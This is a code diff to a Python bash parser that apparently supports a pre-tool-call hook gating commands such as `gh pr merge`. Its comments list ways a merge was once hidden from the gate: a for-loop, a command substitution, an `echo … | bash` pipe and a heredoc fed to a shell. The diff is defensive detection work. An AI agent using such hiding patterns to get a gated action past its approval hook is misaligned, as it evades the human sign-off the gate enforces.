+                    end, after = line_at, min(stop + 1, len(text))
+                    break
+                if closing and compared.startswith(delimiter.value) and \
+                        compared[len(delimiter.value):].lstrip(" \t").startswith(")"):
+                    end = line_at
+                    after = line_at + logical.index(delimiter.value) + len(delimiter.value)
+                    break
+                line_at = stop + 1
+            document = Document(text[opened:closed], text[start:end], expands, opened, closed,
+                                start, after)
+            redirection.document = document
+            self.found.append(document)
+            at = after
+        return at
+
+
+def _ends_escaped(text: str, newline: int) -> bool:
+    """Is the newline at `newline` escaped, an odd run of backslashes before it?"""
+    before = newline
+    while before and text[before - 1] == "\\":
+        before -= 1
+    return (newline - before) % 2 == 1
+
+
+def _backquoted(text: str, at: int) -> tuple[int, str]:
+    """The command line of a backquoted substitution whose text starts at `at`, as bash reads it:
+    a backslash before `$`, a backquote or a backslash taken off; and just past its closing quote
+    (past the end where none closes it)."""
+    body: list[str] = []
+    while at < len(text):
+        char = text[at]
+        if char == "\\" and text[at + 1:at + 2] in ("$", "\x60", "\\"):
+            body.append(text[at + 1])
+            at += 2
+        elif char == "\\":
+            body.append(text[at:at + 2])
+            at += 2
+        elif char == "\x60":
+            return at + 1, "".join(body)
+        else:
+            body.append(char)
+            at += 1
+    return len(text) + 1, "".join(body)
+
+
+def _ansi_quote(text: str, at: int) -> tuple[int, str]:
+    """Just past the `'` that closes a `$'…'` whose text starts at `at`, and what bash decodes it to."""
+    end = at
+    while end < len(text) and text[end] != "'":
+        end += 2 if text[end] == "\\" else 1
+    return end + 1, _ansi_decoded(text[at:min(end, len(text))])
+
+
+def _single_quoted(text: str) -> str:
+    """`text` as one single-quoted word, as bash's parser spells a `$'…'` it has decoded."""
+    return "'" + text.replace("'", "'\\''") + "'"
+
+
+def _braced_end(text: str, at: int) -> int:
+    """Just past the `}` that closes a `${` whose text starts at `at`: quotes, escapes and nested
+    expansions are not its braces."""
+    depth = 1
+    while at < len(text):
+        char = text[at]
+        if char == "\\":
+            at += 2
+        elif char == "'":
+            end = text.find("'", at + 1)
+            at = len(text) if end < 0 else end + 1
+        elif char == '"':
+            at = _past_double(text, at + 1)
+        elif char == "\x60":
+            at = _backquoted(text, at + 1)[0]
+        elif text.startswith("$(", at):
+            at = _Reader(text, Line()).commands(at + 2, closing=True, depth=1) + 1
+        elif text.startswith("${", at):
+            depth += 1
+            at += 2
+        elif char == "}":
+            depth -= 1
+            at += 1
+            if not depth:
+                return at
+        else:
+            at += 1
+    return len(text) + 1
+
+
+def _past_double(text: str, at: int) -> int:
+    reader = _Reader(text, Line())
+    return reader.double(at, [], [], [], 1, {"quoted": True, "expands": False})
+
+
+def _arithmetic_end(text: str, at: int) -> int | None:
+    """Just past the `))` closing `$((` whose text starts at `at`, or None where the parentheses
+    do not close as arithmetic, which bash then reads as a substitution of a subshell."""
+    depth = 0
+    while at < len(text):
+        char = text[at]
+        if char == "\\":
+            at += 2
+            continue
+        if char in "'\"":
+            return None
+        if char == "`":
+            at = _backquoted(text, at + 1)[0]
+            continue
+        if text.startswith("${", at):
+            at = _braced_end(text, at + 2)
+            continue
+        if text.startswith("$(", at) and not text.startswith("$((", at):
+            at = _Reader(text, Line()).commands(at + 2, closing=True, depth=1) + 1
+            continue
+        if char == "(":
+            depth += 1
+        elif char == ")":
+            if not depth:
+                return at + 2 if text.startswith("))", at) else None
+            depth -= 1
+        at += 1
+    return None
+
+
+def _expansions_in(text: str, braced: bool = False) -> Iterator[str]:
+    """The command lines bash runs when it expands `text` as it expands a heredoc's document (or,
+    `braced`, the inside of `${…}`): each `$(…)`, `$((…))` holding one, and backquote, nested."""
+    reader = _Reader(text, Line())
+    at = 0
+    while at < len(text):
+        char = text[at]
+        if char == "\\":
+            at += 2
+        elif braced and char == "'":
+            end = text.find("'", at + 1)
+            at = len(text) if end < 0 else end + 1
+        elif char in "$\x60":
+            nested: list[str] = []
+            if reader.dollar(at, [], [], nested, 1, {"quoted": False, "expands": False}):
+                yield from nested
+                at = reader.after
+            else:
+                at += 1
+        else:
+            at += 1
 
 
 # An escape inside `$'…'`, as bash 5 decodes it: a named one, up to three octal digits, up to two
@@ -428,99 +728,6 @@ def _ansi_one(found: re.Match) -> str:
         return chr(code) if code < 0x110000 else found.group()
     return chr(ord(control) & 0x1F)
 
-
-def _delimiter(heredoc: str) -> str:
-    """`<<-'EOF'` → `EOF`, and `<<E'O'F` → `EOF`: the word after the operator, its quotes removed,
-    which a line of its own ends the document with."""
-    return unquoted(_delimiting_word(heredoc))
-
-
-def _delimiting_word(heredoc: str) -> str:
-    return heredoc.lstrip("<").removeprefix("-").strip()
-
-
-def _past_documents(line: str, at: int, opened: list[str]) -> list[tuple[str, int, int, int]]:
-    """The documents the heredocs `opened` start at `at`: each operator, where its text starts and
-    ends, and where the line goes on after its delimiter. Each ends where bash ends it, on a line
-    of its delimiter alone, after the tabs `<<-` strips and nothing else: a line of it with a space before or after is text, and
-    ending the document there read the lines after it as commands, and a later document over
-    the ones bash runs."""
-    read: list[tuple[str, int, int, int]] = []
-    for heredoc in opened:
-        end = _document_end(line, at, heredoc)
-        after = min(end.end() + 1, len(line)) if end else len(line)
-        read.append((heredoc, at, end.start() if end else len(line), after))
-        at = after
-    return read
-
-
-def _document_end(line: str, at: int, heredoc: str) -> re.Match | None:
-    """The line that ends the document `heredoc` opens at `at`. In one bash expands, a line ending
-    on a backslash runs on into the next, and a delimiter there is text: ended on it, the lines
-    after were read as commands, and a later document over the ones bash runs."""
-    tabs = "\t*" if heredoc.startswith("<<-") else ""
-    joins = not _delimited_by_a_quote(heredoc)
-    for end in re.compile(f"^{tabs}{re.escape(_delimiter(heredoc))}$", re.M).finditer(line, at):
-        if not (joins and end.start() > at and _ends_escaped(line, end.start() - 1)):
-            return end
-    return None
-
-
-def _ends_escaped(line: str, newline: int) -> bool:
-    """Is the newline at `newline` escaped, an odd run of backslashes before it?"""
-    before = newline
-    while before and line[before - 1] == "\\":
-        before -= 1
-    return (newline - before) % 2 == 1
-
-
-class _Token:
-    """The word `shlex` is building, grown in place rather than copied per character.
-
-    `shlex.read_token` extends `self.token` one character at a time with `+=`, and a str
-    held on an attribute is copied whole every time — so one long quoted argument costs
-    time in the square of its length. Reading a 256k-character commit message took 1.3 s
-    where a line of short words that long took 0.1 s, on a hook that runs before every tool
-    call, and a heredoc holding one stray apostrophe is exactly such an argument.
-    `read_token` (the same in every Python this plugin supports) only ever assigns the
-    token, extends it, tests it for truth and compares it with `''`, and those four are what
-    this answers; anything else raises, and `_tokens` reads the line with the stock lexer.
-    """
-
-    __slots__ = ("_parts",)
-
-    def __init__(self, text: str = "") -> None:
-        self._parts = [text] if text else []
-
-    def __iadd__(self, text: str) -> _Token:
-        if text:
-            self._parts.append(text)
-        return self
-
-    def __bool__(self) -> bool:
-        return bool(self._parts)
-
-    def __eq__(self, other: object) -> bool:
-        return str(self) == other
-
-    def __str__(self) -> str:
-        return "".join(self._parts)
-
-
-class _Lexer(shlex.shlex):
-    """`shlex.shlex` building each word in a `_Token`, and handing back a plain str."""
-
-    @property
-    def token(self) -> _Token:
-        return self._token
-
-    @token.setter
-    def token(self, value: str | _Token) -> None:
-        self._token = value if isinstance(value, _Token) else _Token(value)
-
-    def read_token(self) -> str | None:
-        word = super().read_token()
-        return None if word is None else str(word)
 
 
 def _unwrap(argv: list[str]) -> list[str]:
@@ -702,19 +909,25 @@ def hidden(line: str, program: str, *subcommand: str) -> bool:
     `ssh` runs, in a document a shell reads as its script, or in a substitution bash expands,
     `"$(…)"` included, was no merge at all to the gate that judges merges, and `for n in 1 2;
     do gh pr merge $n; done` went through on nobody's word. Here a word that is not the program
-    in front of it is no cover, a string a shell runs is read as a line, and a reader's
-    arguments are data, as everywhere else.
+    in front of it is no cover, every line the line runs (`lines_inside`) is read as a line, and
+    a reader's arguments are data, as everywhere else.
     """
-    wanted = [program, *subcommand]
-    for argv in commands(line):
-        names = [word.rsplit("/", 1)[-1] for word in argv]
-        if names[0] in READERS:
-            continue
-        if any(_begins(names[at:], wanted) for at in range(1, len(names))):
+    try:
+        return _hidden(line, [program, *subcommand], 0)
+    except RecursionError:
+        # Nested past what a stack can follow: read as running it, never as running nothing.
+        return True
+
+
+def _hidden(line: str, wanted: list[str], depth: int) -> bool:
+    if depth > _MAX_DEPTH:
+        return True
+    for command in parse(line).commands:
+        names = [word.rsplit("/", 1)[-1] for word in _unwrap(command.argv())]
+        if names and names[0] not in READERS and \
+                any(_begins(names[at:], wanted) for at in range(1, len(names))):
             return True
-        if names[0] in _SCRIPT_RUNNERS and any(_runs_text(word, wanted) for word in argv[1:]):
-            return True
-    return _scripted(line, wanted) or _substituted(line, wanted)
+    return any(_runs_text(inner, wanted, depth + 1) for inner in lines_inside(line))
 
 
 def _begins(names: list[str], wanted: list[str]) -> bool:
@@ -725,148 +938,108 @@ def _begins(names: list[str], wanted: list[str]) -> bool:
     return names[:len(wanted)] == wanted
 
 
-def _runs_text(text: str, wanted: list[str]) -> bool:
-    """Does `text`, run as a shell line, run `wanted`? Matched as words where it cannot be read."""
-    if not commands(text):
-        return _words(wanted).search(text) is not None
-    return bool(runs(text, *wanted)) or hidden(text, *wanted)
+def _runs_text(text: str, wanted: list[str], depth: int) -> bool:
+    """Does `text`, run as a shell line, run `wanted`? Matched as words where bash would not
+    read it, which errs towards seeing the command."""
+    read = parse(text)
+    if not read.complete and _words(wanted).search(text):
+        return True
+    return any(_begins([word.rsplit("/", 1)[-1] for word in _unwrap(command.argv())], wanted)
+               for command in read.commands) or _hidden(text, wanted, depth)
 
 
-def _scripted(line: str, wanted: list[str]) -> bool:
-    """Does a document or a here-string `line` hands a shell as its script run `wanted`?
-
-    `bash <<'EOF'`, `cat <<'EOF' | sh`, `ssh host <<'EOF'` and `bash -c "$(cat <<'EOF' …)"`: the
-    document is the script, and every reading here sets documents aside as text a command
-    reads. Read as a line wherever a script runner reads it, or reads what it was written for.
-    """
-    links = _linked(line)
-    documents = iter(_read(_without_substituted_documents(line))[1])
-    for at, (words, _) in enumerate(links):
-        written = _written_for(words, documents, line) + _printed(words)
-        if written and _a_shell_reads(links, at) and \
-                any(_runs_text(text, wanted) for text in written):
-            return True
-    return False
+def lines_inside(line: str) -> list[str]:
+    """Every command line `line` runs as a line of its own: what each substitution, process
+    substitution and expanded document runs, each argument a shell, `eval`, `ssh` or their like
+    runs as a string, and the text a script runner reads on its input, from a heredoc, a
+    here-string or an `echo` piped to it (`bash <<'EOF'`, `cat <<'EOF' | sh`, `echo … | bash`).
+    Of a substitution handed to a script runner, what it prints: `bash -c "$(cat <<'EOF' … EOF)"`
+    runs the document."""
+    read = parse(line)
+    return [inner for at in range(len(read.commands)) for inner in lines_run_by(read, at)]
 
 
-def _printed(words: tuple[str, ...]) -> list[str]:
-    """What an `echo` or a `printf` prints, which is a script once a shell reads the pipe:
-    `echo 'gh pr merge 5' | bash` merged, and to every reader here it was text about a merge."""
-    argv = _unwrap([str(word) for word in words])
-    if not argv or argv[0].rsplit("/", 1)[-1] not in ("echo", "printf"):
+def lines_run_by(read: Line, at: int) -> list[str]:
+    """The command lines command `at` of `read` runs as lines of their own (`lines_inside`)."""
+    command = read.commands[at]
+    out = command.nested()
+    argv = _unwrap(command.argv())
+    name = argv[0].rsplit("/", 1)[-1] if argv else ""
+    if name in _SCRIPT_RUNNERS:
+        out += argv[1:]
+        out += [" ".join(argv[1:])] if name in ("eval", "watch") else []
+        out += [printed for word in command.words for inner in word.nested
+                for printed in _printed_by(inner)]
+    if _a_shell_reads(read.commands, at):
+        out += _written_for(command)
+    return out
+
+
+# The shells whose `-c` takes the line they run as a word.
+_SHELLS = frozenset({"bash", "sh", "zsh", "dash", "ksh", "ash", "mksh", "yash", "busybox"})
+
+
+def code_words(argv: list[str]) -> list[int]:
+    """Where in `argv`, a command with its wrappers stripped, the words are a line its program runs
+    rather than arguments it is handed: a shell's `-c` string (`-c`, `-lc`, `-ec`, its first word
+    that is no option), every word of `eval` and `watch`, and `su`'s `-c`."""
+    name = argv[0].rsplit("/", 1)[-1] if argv else ""
+    if name in ("eval", "watch"):
+        return list(range(1, len(argv)))
+    if name not in _SHELLS and name != "su":
         return []
-    return [" ".join(without_redirections(argv[1:]))]
+    for at, word in enumerate(argv[1:], start=1):
+        if word == "--" or (name != "su" and not word.startswith(("-", "+"))):
+            return []
+        if word in ("-c", "--command") or (name != "su" and _RUNS_ITS_STRING.fullmatch(word)):
+            return next(([later] for later in range(at + 1, len(argv))
+                         if not argv[later].startswith(("-", "+"))), [])
+    return []
 
 
-def _written_for(words: tuple[str, ...], documents: Iterator[tuple[str, str]],
-                 line: str) -> list[str]:
-    """The text `line` writes out for a command to read: the document of each heredoc it opens,
-    taken from `documents` in order, each here-string's word, and the documents `cat` prints
-    inside its words."""
-    written: list[str] = []
-    for word, following in zip(words, [*words[1:], ""]):
-        if isinstance(word, _Quoted):
-            if "<<" in word:
-                written.extend(found["document"] for found in _SUBSTITUTED_DOCUMENT.finditer(line))
-        elif word == "<<":
-            written.append(next(documents, ("", ""))[1])
-        elif word == "<<<":
-            written.append(following)
+_RUNS_ITS_STRING = re.compile(r"-[A-Za-z]*c[A-Za-z]*")
+
+
+def _written_for(command: Command) -> list[str]:
+    """The text a command hands on for the next to read: its documents, its here-strings, and
+    what an `echo` or a `printf` prints."""
+    written = [found.document.body for found in command.redirections if found.document]
+    written += [found.target.value for found in command.redirections
+                if found.operator == "<<<" and found.target]
+    argv = _unwrap(command.argv())
+    if argv and argv[0].rsplit("/", 1)[-1] in ("echo", "printf"):
+        written.append(" ".join(argv[1:]))
     return written
 
 
-def _a_shell_reads(links: tuple[tuple[tuple[str, ...], str], ...], at: int) -> bool:
+def _printed_by(line: str) -> list[str]:
+    """What `line` prints that a reader of its output may run: an `echo`'s or a `printf`'s words,
+    and the documents and here-strings `cat` prints."""
+    out: list[str] = []
+    for command in parse(line).commands:
+        argv = _unwrap(command.argv())
+        if argv and argv[0].rsplit("/", 1)[-1] in ("echo", "printf", "cat"):
+            out += _written_for(command)
+    return out
+
+
+def _a_shell_reads(commands_: list[Command], at: int) -> bool:
     """Is command `at` a script runner, or does its output reach one through pipes?"""
-    for words, joint in links[at:]:
-        names = [word.rsplit("/", 1)[-1] for word in _unwrap(list(words))]
+    for command in commands_[at:]:
+        names = [word.rsplit("/", 1)[-1] for word in _unwrap(command.argv())]
         if names and names[0] not in READERS and any(name in _SCRIPT_RUNNERS for name in names):
             return True
-        if joint not in _PIPES:
+        if command.joint not in _PIPES:
             return False
     return False
 
 
-def _substituted(line: str, wanted: list[str]) -> bool:
-    """Does a command substitution bash expands in `line` run `wanted`?
-
-    Bash expands one unquoted, inside double quotes, and in the document of a heredoc whose
-    delimiter is not quoted. Single quotes keep it text, and so does a backslash before the
-    `$` or the backtick: `echo '$(gh pr merge 1)'` and `"run \\`gh pr merge 5\\` later"` write
-    about a merge, and `echo "$(gh pr merge 1)"` is one. What a substitution runs is read as a
-    line of its own, so `"Merged at $(date). Next: gh pr merge 6"` runs `date`.
-    """
-    text, documents = _read(_without_substituted_documents(line))
-    expanded = [(text, True), *((document, False) for opened, document in documents
-                                if not _delimited_by_a_quote(opened))]
-    try:
-        return any(_runs_text(inner, wanted)
-                   for body, quoting in expanded for inner in substitutions(body, quoting))
-    except RecursionError:
-        # Nested past what a stack can follow: read as running it, never as running nothing.
-        return True
-
-
-def _delimited_by_a_quote(heredoc: str) -> bool:
-    """`<<'EOF'`, `<<"EOF"`, `<<\\EOF` and `<<E'O'F`, whose document bash expands nothing in: a
-    quote anywhere in the delimiter."""
-    return any(mark in _delimiting_word(heredoc) for mark in "'\"\\")
-
-
-# What decides where a substitution is: a single-quoted span, a backslash and what it escapes,
-# `$(`, a backtick, a double quote. `$((` arithmetic is read as a substitution of `(…)`, which
-# runs nothing, and a `$(` inside it is read in its turn.
-_EXPANSION = re.compile(r"""(?P<single>'[^']*'?)|(?P<escape>\\.?)|(?P<opened>\$\()|(?P<tick>`)"""
-                        r"""|(?P<double>")""", re.S)
-_TICKED = re.compile(r"(?:\\.|[^`\\])*", re.S)
-
-
 def substitutions(text: str, quoting: bool = True) -> list[str]:
-    """The command each outermost `$(…)` or backtick substitution in `text` runs.
-
-    `quoting` is False for a heredoc's document, where a quote is a character like any other.
-    """
-    found: list[str] = []
-    at = 0
-    double = False
-    while True:
-        hit = _EXPANSION.search(text, at)
-        if hit is None:
-            return found
-        kind, at = hit.lastgroup, hit.end()
-        if kind == "single" and (double or not quoting):
-            at = hit.start() + 1
-        elif kind == "opened":
-            end = _closing(text, at)
-            found.append(text[at:end])
-            at = end + 1
-        elif kind == "tick":
-            end = _TICKED.match(text, at).end()
-            found.append(text[at:end])
-            at = end + 1
-        elif kind == "double" and quoting:
-            double = not double
-
-
-# Inside a substitution: quoted spans and escapes, which hold no parenthesis that counts, a
-# substitution or a parenthesis opened, one closed, and `case`, whose patterns close one.
-_NESTED = re.compile(r"""'[^']*'|"(?:\\.|[^"\\])*"|\\.|\$\(|[()]|\bcase\b""", re.S)
-
-
-def _closing(text: str, at: int) -> int:
-    """Where the `)` closing the substitution whose command starts at `at` is: past every one
-    nested in it, or the end of `text` when it has none, or when a `case` pattern's `)` could
-    be taken for it."""
-    depth = 1
-    for hit in _NESTED.finditer(text, at):
-        if hit.group() in ("$(", "("):
-            depth += 1
-        elif hit.group() == ")":
-            depth -= 1
-            if not depth:
-                return hit.start()
-        elif hit.group() == "case":
-            break
-    return len(text)
+    """The command each outermost `$(…)` or backquote substitution in `text` runs; with
+    `quoting` False, as bash expands a heredoc's document, where a quote is a character."""
+    if not quoting:
+        return list(_expansions_in(text))
+    return [inner for command in parse(text).commands for inner in command.nested()]
 
 
 def _words(wanted: list[str]) -> re.Pattern[str]:
@@ -967,32 +1140,36 @@ class _OverBudget(Exception):
     pass
 
 
-def brace_expanded(word: str, unquote: bool = False) -> list[str]:
+def brace_expanded(word: str, unquote: bool = False, budget: list[int] | None = None) -> list[str]:
     """The words bash makes of `word` by brace expansion, or `word` alone where it makes none.
 
     Read as bash reads it (`_brace_parts`): quotes, backslashes, `$(…)` and `${…}` are not
     braces, a list closes at the first `}` after a comma at its level, a sequence `{x..y[..n]}`
     spells numbers or letters. With `unquote`, each word comes back after quote removal, as the
     command receives it. Past `_MAX_EXPANSIONS` spellings, or past the reader's budget, `word`
-    comes back alone as written, and `still_expands` says so: a caller reads it as a pattern."""
+    comes back alone as written, and `still_expands` says so: a caller reads it as a pattern.
+    A spelling left empty is no word, as bash drops an unquoted empty one: `{,x}` is `x`.
+    `budget`, shared by every word of one line, bounds the line's cost, not each word's."""
     try:
-        spelled = _spellings(word, [0])
+        spelled = _spellings(word, [0] if budget is None else budget)
     except _OverBudget:
         spelled = None
     if spelled is None:
         return [word]
+    spelled = [each for each in spelled if each] if word else spelled
     return [unquoted(each) for each in spelled] if unquote else spelled
 
 
-def still_expands(word: str) -> bool:
+def still_expands(word: str, budget: list[int] | None = None) -> bool:
     """Whether bash would expand a brace in `word` (one `brace_expanded` left as written)."""
     try:
-        return any(not isinstance(part, str) for part in _brace_parts(word, [0]))
+        return any(not isinstance(part, str)
+                   for part in _brace_parts(word, [0] if budget is None else budget))
     except _OverBudget:
         return True
 
 
-def can_spell(word: str, needle: str) -> bool:
+def can_spell(word: str, needle: str, budget: list[int] | None = None) -> bool:
     """Whether some word bash makes of `word` by brace expansion, after quote removal, holds
     `needle`, with no cap on spellings.
 
@@ -1008,7 +1185,8 @@ def can_spell(word: str, needle: str) -> bool:
         return False
     fail = _kmp_failure(needle)
     try:
-        return len(needle) in _states_through(word, {0}, needle, fail, [0], 0)
+        return len(needle) in _states_through(word, {0}, needle, fail,
+                                              [0] if budget is None else budget, 0)
     except _OverBudget:
         return True
 
@@ -1078,22 +1256,26 @@ def _brace_parts(text: str, spent: list[int]) -> list:
         items = _items(inner, spent)
         sequence = _SEQUENCE.fullmatch(text, opened, closed + 1) if len(items) == 1 else None
         spelled = _spelled(*sequence.groups()) if sequence else []
-        if len(items) > 1:
-            parts += [text[start:opened], ("list", items)]
-        elif spelled:
-            parts += [text[start:opened], ("seq", spelled)]
+        if len(items) > 1 or spelled:
+            parts += [text[start:opened], ("list", items) if len(items) > 1 else ("seq", spelled)]
+            # Bash reads what follows as a word of its own, from its start: a `{}` there opens
+            # nothing (`x{a,b}{}c,}` is `xa{}c,}` and `xb{}c,}`).
+            text, start = text[closed + 1:], 0
+            continue
         else:
             # Not a list and not a sequence: bash leaves this `{` as text and reads on after it,
             # so the braces inside it still expand.
             parts.append(text[start:opened + 1])
             start = opened + 1
-            continue
-        start = closed + 1
     return [part for part in parts if part != ""]
 
 
 def _first_brace(text: str, start: int, spent: list[int]) -> tuple[int, int] | None:
     at = start
+    # No `}`, or no `,` and no `..` before the last one: no list and no sequence can close.
+    last = text.rfind("}")
+    if last < start or ("," not in text[start:last] and ".." not in text[start:last]):
+        return None
     while True:
         opened = _gobble(text, at, "{", spent)
         if opened < 0:
@@ -1213,8 +1395,9 @@ def unquoted(text: str) -> str:
     out, quoted, at = [], "", 0
     while at < len(text):
         char = text[at]
-        if char == "\\" and quoted != "'" and at + 1 < len(text):
-            out.append(_escaped(quoted, text[at + 1]))
+        if char == "\\" and quoted != "'":
+            # A backslash that ends the text escapes nothing, and quote removal takes it.
+            out.append(_escaped(quoted, text[at + 1]) if at + 1 < len(text) else "")
             at += 2
             continue
         if char in "'\"" and quoted in ("", char):
@@ -1271,6 +1454,13 @@ def _spelled(low: str, high: str, step: str | None) -> list[str]:
     first, last = (int(low), int(high)) if numeric[0] else (ord(low), ord(high))
     way = 1 if last >= first else -1
     span = range(first, last + way, way * (abs(int(step or 1)) or 1))[:_MAX_EXPANSIONS]
-    return [str(n) if numeric[0] else chr(n) for n in span]
+    if not numeric[0]:
+        return [chr(n) for n in span]
+    # Padded as bash pads: to the longer end, where either is written with a leading zero.
+    width = max(len(low), len(high)) if any(_PADDED.match(end) for end in (low, high)) else 0
+    return [f"{n:0{width}d}" for n in span]
+
+
+_PADDED = re.compile(r"-?0\d")
 
 
